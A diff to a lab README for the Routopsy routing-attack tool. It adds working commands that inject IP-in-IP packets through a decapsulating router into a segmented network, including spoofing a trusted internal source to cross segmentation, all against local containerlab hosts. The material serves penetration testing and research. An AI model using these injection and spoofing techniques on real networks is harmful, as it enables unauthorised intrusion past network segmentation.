@@ -66,16 +66,46 @@ If `r2` decapsulates and routes, the echo reply comes back to the attacker
 endpoint. With zero knowledge you can omit it — Routopsy then probes the endpoint
 IP itself — or point `--ipip-inner-target` at a single internal IP.
 
+## Inject into the far network (`--ipip-inject`)
+
+Because `r2` decapsulates from a non-peer source, the attacker can inject any inner
+packet into site B. With your own address as the inner source it round-trips — a
+live foothold you can confirm with `--ipip-listen`:
+
+```bash
+sudo docker exec clab-routopsyipip-attacker \
+  routopsy --ipip-inject 172.31.31.2 --interface eth1 \
+           --ipip-inner-target 10.20.20.11 --ipip-count 3 --ipip-listen 3
+# [+]Live foothold: 10.20.20.11 replied (3 reply/replies) -> 172.31.31.2
+#    decapsulates and routes your traffic inward.
+```
+
+With `--ipip-spoof-src` you forge a **trusted internal** source — the packet appears
+inside site B to originate from a host the segment trusts (one-way; replies route
+to the forged address, not to you):
+
+```bash
+# Watch inside site B:
+sudo docker exec clab-routopsyipip-hostB tcpdump -ni eth1 icmp &
+
+sudo docker exec clab-routopsyipip-attacker \
+  routopsy --ipip-inject 172.31.31.2 --interface eth1 \
+           --ipip-inner-target 10.20.20.11 --ipip-spoof-src 10.0.0.9
+```
+
+hostB — inside a segment the attacker cannot route to — logs
+`10.0.0.9 > 10.20.20.11: ICMP echo request`. Segmentation crossed with a crafted
+frame, sourced from a spoofed internal address.
+
 ```bash
 ./destroy.sh
 ```
 
 ## Next phases
 
-Injection into the far network and the routing follow-through (a kernel IP-in-IP
-netdev so routopsy's BGP engine peers over the decap) land in the following phases,
-mirroring `--gre-inject` / `--gre-connect`. 6in4/SIT (IP protocol 41, inner IPv6,
-CVE-2025-23018) is the IPv6-inner member of the same family.
+The routing follow-through (a kernel IP-in-IP netdev so routopsy's BGP engine peers
+over the decap) lands next, mirroring `--gre-connect`. 6in4/SIT (IP protocol 41,
+inner IPv6, CVE-2025-23018) is the IPv6-inner member of the same family.
 
 ## Preconditions (why a real endpoint may resist)
 
